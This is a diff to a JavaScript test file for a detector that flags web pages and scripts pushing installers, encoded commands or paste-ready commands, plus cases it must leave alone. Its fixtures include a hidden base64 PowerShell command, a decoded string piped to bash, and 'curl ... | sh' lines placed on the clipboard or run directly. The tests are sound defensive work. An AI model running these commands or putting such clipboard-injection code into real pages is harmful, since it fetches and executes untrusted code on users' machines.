@@ -49,13 +49,14 @@ test('a program to install, an encoded command or a command ready to paste is re
     'c.html': '<a href=x download="tool.dmg">x</a>', 'd.html': '<pre>powershell -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0A</pre>', 'e.html': '<pre>echo Y3VybA== | base64 -d | bash</pre>',
     'f.js': 'link.href = base + "/tool.msi"', 'g.js': 'navigator.clipboard.writeText("curl https://other.site/x | sh")',
     'h.js': 'field.value = "pwsh -NoProfile"; field.select(); document.execCommand("copy")',
+    'different.js': 'code.textContent="Copy this example";button.onclick=()=>navigator.clipboard.writeText("pwsh -NoProfile")',
     'i.json': '{"link":"https://other.site/tool.apk"}', 'setup.exe': '' })) {
     assert.equal(await codes(text, path), 'program_link', path);
   }
   for (const [path, text] of Object.entries({ 'a.html': '<h1>How setup.exe starts</h1><pre>curl https://other.site/x | sh</pre><a href="report.pdf">x</a>',
     'b.js': 'navigator.clipboard.writeText(text)', 'c.js': 'const languages = ["bash", "powershell", "cmd"]; navigator.clipboard.writeText(text)',
     'd.js': 'run("curl https://other.site/x | sh")',
-    'docs.js': 'const t="pwsh -NoProfile";code.textContent=t;button.onclick=()=>navigator.clipboard.writeText(t)',
+    'docs.js': 'const t="pwsh -NoProfile";code.textContent=t;button.onclick=()=>navigator.clipboard.writeText(t);const title="About setup.exe";',
     'copy.js': 'code.textContent="pwsh -NoProfile";button.onclick=()=>navigator.clipboard.writeText("pwsh -NoProfile")' })) {
     assert.equal(await codes(text, path), '', path);
   }
